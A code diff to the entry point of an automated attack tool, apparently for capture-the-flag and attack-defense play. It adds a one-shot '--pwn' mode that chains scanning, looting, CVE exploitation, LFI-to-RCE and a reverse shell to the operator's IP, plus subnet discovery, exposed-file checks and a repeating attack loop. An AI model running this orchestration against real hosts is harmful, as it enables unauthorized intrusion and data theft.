@@ -7,7 +7,8 @@ from urllib.parse import urlparse
 
 from . import (config, scanner, web, loot as loot_mod, playbook, ai, farm_export,
                advisor, ui, engine, repl, payloads, report as report_mod,
-               memory_store, flags as flags_mod, exploit)
+               memory_store, flags as flags_mod, exploit, exploits_cve,
+               discover as discover_mod, kb, report_html)
 
 
 def _host_only(target: str) -> str:
@@ -63,6 +64,15 @@ def build_parser():
     p.add_argument("--parallel", type=int, default=0, metavar="N",
                    help="with many targets: scan N hosts at once (default: auto)")
     p.add_argument("--quiet", action="store_true", help="skip the banner")
+    p.add_argument("--exploit", action="store_true",
+                   help="auto-run scriptable CVE exploits + LFI->RCE (authorized targets)")
+    p.add_argument("--html", metavar="FILE", default=None, help="write an HTML report")
+    p.add_argument("--discover", metavar="CIDR", default=None,
+                   help="find live hosts in a subnet first (e.g. 10.0.0.0/24)")
+    p.add_argument("--loop", type=int, default=0, metavar="SEC",
+                   help="attack-defense: re-run + re-submit every SEC seconds (Ctrl+C to stop)")
+    p.add_argument("--pwn", metavar="YOUR_IP", default=None,
+                   help="one-shot: --auto --loot --steps --exploit --shell YOUR_IP:4444 --report")
     return p
 
 
@@ -72,6 +82,20 @@ BANNER = r"""
  |_| \___|\__/\___/|_| |_/>  <    recon -> triage -> loot -> farm
                         /_/\_\\
 """
+
+
+def _apply_pwn(args):
+    """--pwn YOUR_IP = sensible one-shot full attack."""
+    if getattr(args, "pwn", None):
+        args.auto = True
+        args.loot = True
+        args.steps = True
+        args.exploit = True
+        if not args.shell:
+            args.shell = f"{args.pwn}:4444"
+        if not args.report:
+            args.report = "pwn_report.md"
+    return args
 
 
 def run_one(host, args):
@@ -131,10 +155,29 @@ def run_one(host, args):
         report.append(f"  CONFIRMED {h.cls} at {h.base}{h.path}?{h.param}=")
     rep["web"] = web_hits
 
+    # 3a) wider web: exposed sensitive files (.git/.env/backups/phpinfo...)
+    if http_bases:
+        print(ui.header("\n# Exposed-file check"))
+        extra = []
+        for base in http_bases:
+            for path, note in web.sensitive(base):
+                extra.append((f"{base.rstrip('/')}{path}", note))
+        if extra:
+            rep.setdefault("loot", [])
+            rep["loot"] += [("exposed:" + p, n) for p, n in extra]
+
     # 3b) semi-auto exploitation: fire a reverse shell through confirmed cmd-injection
     if getattr(args, "shell", None) and web_hits:
         lhost, _, lport = args.shell.partition(":")
         exploit.autoshell(web_hits, lhost, lport or "4444")
+
+    # 3c) auto-exploit: scriptable CVEs + LFI->RCE source disclosure
+    if getattr(args, "exploit", False):
+        lhost = (args.shell or (args.pwn + ":4444" if getattr(args, "pwn", None) else "")).partition(":")[0]
+        lport = (args.shell or "").partition(":")[2] or "4444"
+        exploits_cve.run_matching(host, services, lhost or host, lport)
+        if web_hits:
+            exploit.lfi_to_rce(web_hits, host)
 
     # 4) loot
     if args.loot:
@@ -166,10 +209,15 @@ def run_one(host, args):
     # 7) collect + (optionally) submit any flags we captured
     captured = flags_mod.report(host, rep, getattr(args, "submit", None))
 
-    # report export
+    tip = engine.next_step(host, open_ports, web_hits, rep.get("findings", []))
+
+    # report export (markdown + optional HTML)
     if args.report:
         path = report_mod.write(rep, args.report)
         print(ui.green(f"\n# report written: {path}"))
+    if getattr(args, "html", None):
+        hp = report_html.write(rep, args.html, tip)
+        print(ui.green(f"# HTML report written: {hp}"))
 
     # 8) persist per-host memory
     if not getattr(args, "no_memory", False):
@@ -178,7 +226,6 @@ def run_one(host, args):
             print(ui.dim(f"# memory updated: {mp}"))
 
     # 9) TL;DR — the single best next move + how long it took
-    tip = engine.next_step(host, open_ports, web_hits, rep.get("findings", []))
     print(ui.header("\n# ➤ NEXT  ") + ui.bold(tip))
     print(ui.dim(f"  ({len(open_ports)} open ports, {len(web_hits)} web vuln(s), "
                  f"{len(captured)} flag(s) · {time.time() - t_start:.1f}s)"))
@@ -214,25 +261,52 @@ def main(argv=None):
     if raw and raw[0] in ("payload", "payloads", "rev"):
         payloads.run(raw[1:])
         return
+    # subcommand: `kb [dir]` — dump the offline knowledge base
+    if raw and raw[0] in ("kb", "knowledge"):
+        kb.run(raw[1:])
+        return
 
     args = build_parser().parse_args(raw)
+    _apply_pwn(args)
     from . import __version__
     if not getattr(args, "quiet", False):
         print(ui.cyan(BANNER % __version__))
-    hosts = _collect_targets(args)
+
+    hosts = []
+    if getattr(args, "discover", None):
+        hosts += discover_mod.discover(args.discover)
+    hosts += _collect_targets(args)
+    # de-dup, keep order
+    seen = set(); hosts = [h for h in hosts if not (h in seen or seen.add(h))]
     if not hosts:
         print("no target. usage: run.py <ip> [--auto --loot --steps]  "
-              "| run.py --targets file.txt  | run.py advise <topic>")
+              "| run.py --discover 10.0.0.0/24  | run.py advise <topic>")
         return
 
+    # attack-defense loop: keep hitting + resubmitting every N seconds
+    if getattr(args, "loop", 0) and args.loop > 0:
+        rnd = 0
+        try:
+            while True:
+                rnd += 1
+                print(ui.magenta(f"\n{'#'*60}\n# ROUND {rnd}  ({time.strftime('%H:%M:%S')})\n{'#'*60}"))
+                _run_targets(hosts, args)
+                print(ui.dim(f"\n# round {rnd} done — sleeping {args.loop}s (Ctrl+C to stop)"))
+                time.sleep(args.loop)
+        except KeyboardInterrupt:
+            print(f"\n[stopped after {rnd} round(s)]")
+        return
+
+    _run_targets(hosts, args)
+
+
+def _run_targets(hosts, args):
     if len(hosts) == 1:
         try:
             run_one(hosts[0], args)
         except KeyboardInterrupt:
             print("\n[interrupted]")
         return
-
-    # many targets: run them concurrently, buffer each host's output, print when done
     conc = args.parallel if args.parallel > 0 else min(len(hosts), 5)
     print(ui.magenta(f"# {len(hosts)} targets, {conc} at a time\n"))
     _run_many(hosts, args, conc)
